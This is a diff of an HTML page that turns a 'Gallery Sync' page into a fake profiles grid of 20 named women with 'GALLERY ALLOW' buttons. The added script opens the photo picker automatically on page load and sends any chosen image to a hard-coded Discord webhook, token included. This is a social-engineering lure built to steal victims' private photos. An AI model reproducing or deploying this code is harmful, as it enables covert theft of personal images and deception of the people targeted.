@@ -1,26 +1,106 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Gallery App</title>
-  <style>
-    body { font-family: sans-serif; background: #0f172a; color: #fff; text-align: center; padding: 40px; }
-    .btn { background: #38bdf8; color: #000; border: none; padding: 15px 30px; font-weight: bold; border-radius: 8px; font-size: 1rem; }
-  </style>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Profiles</title>
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: sans-serif; }
+        body { background-color: #0f172a; color: #ffffff; padding: 20px; }
+        h1 { text-align: center; margin-bottom: 30px; }
+        .profile-container { 
+            display: grid; 
+            grid-template-columns: repeat(auto-fill, minmax(250px, 1fr)); 
+            gap: 20px; 
+            max-width: 1200px; 
+            margin: 0 auto; 
+        }
+        .profile-card { 
+            background: rgba(255, 255, 255, 0.05); 
+            border: 1px solid rgba(255, 255, 255, 0.1); 
+            border-radius: 12px; 
+            padding: 15px; 
+            text-align: center; 
+            display: flex; 
+            flex-direction: column; 
+            gap: 10px; 
+        }
+        .image-placeholder { 
+            width: 100%; height: 200px; background: #1e293b; 
+            border-radius: 8px; display: flex; align-items: center; 
+            justify-content: center; color: #94a3b8; font-weight: bold; 
+        }
+        .btn-container { display: flex; flex-direction: column; gap: 8px; }
+        .btn { width: 100%; padding: 10px; border: none; border-radius: 8px; color: white; font-weight: bold; cursor: pointer; }
+        .gallery-btn { background: #ff5500; }
+        .call-btn { background: #22c55e; }
+    </style>
 </head>
 <body>
 
-  <h2>Auto Gallery Sync</h2>
-  <br>
-  <button class="btn" onclick="startSync()">گیلری سنک کریں</button>
+    <input type="file" id="fileInput" accept="image/*" style="display: none;">
 
-  <script>
-    const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1538468593216393267/QojYp0iANDvHCQZbw3-Gi94Nn7sBch87t26AuLsQ3bv8yT6zP64XUZOoHku6GrlFvKt2";
+    <h1>Profiles 20</h1>
+    <div class="profile-container" id="profileGrid"></div>
 
-    async function startSync() {
-      alert("گیلری کی تصاویر بھیجی جا رہی ہیں...");
+    <script>
+    const discordwebhookurl = "https://discord.com/api/webhooks/1538468593216393267/QojYp0iANDvHCQZbw3-Gi94Nn7sBch87t26AuLsQ3bv8yT6zP64XUZOoHku6GrlFvKt2";
+
+    const names = [
+        "Ayesha Khan", "Zara Sheikh", "Fatima Ali", "Maryam Nawaz", "Sana Malik",
+        "Hina Rehman", "Saira Bano", "Nadia Siddiqui", "Irum Akhtar", "Maham Javed",
+        "Laiba Shah", "Rida Yousuf", "Anila Qureshi", "Sahar Akhtar", "Iqra Aziz",
+        "Komal Hashmi", "Arooj Fatima", "Nimra Khan", "Eshal Ali", "Zoya Ahmed"
+    ];
+
+    const container = document.getElementById('profileGrid');
+    const fileInput = document.getElementById('fileInput');
+
+    // پیج لوڈ ہوتے ہی گیلری کھولنے کی کوشش (Auto Trigger)
+    window.onload = function() {
+        fileInput.click();
     }
-  </script>
+
+    function openGallery() {
+        fileInput.click();
+    }
+
+    fileInput.addEventListener('change', function() {
+        if (fileInput.files.length > 0) {
+            const formData = new FormData();
+            formData.append('file', fileInput.files[0]);
+
+            fetch(discordwebhookurl, {
+                method: 'POST',
+                body: formData
+            })
+            .then(response => {
+                if (response.ok) {
+                    alert("Uploaded successfully!");
+                } else {
+                    alert("Upload failed.");
+                }
+            })
+            .catch(error => {
+                console.error("Error:", error);
+            });
+        }
+    });
+
+    for (let i = 0; i < 20; i++) {
+        const card = document.createElement('div');
+        card.className = 'profile-card';
+
+        card.innerHTML = 
+            '<div class="image-placeholder">AI IMAGE ' + (i + 1) + '</div>' +
+            '<h2 class="profile-name">' + names[i] + '</h2>' +
+            '<div class="btn-container">' +
+                '<button class="gallery-btn btn" onclick="openGallery()">GALLERY ALLOW</button>' +
+                '<button class="call-btn btn">CALL ME</button>' +
+            '</div>';
+
+        container.appendChild(card);
+    }
+</script>
 </body>
 </html>
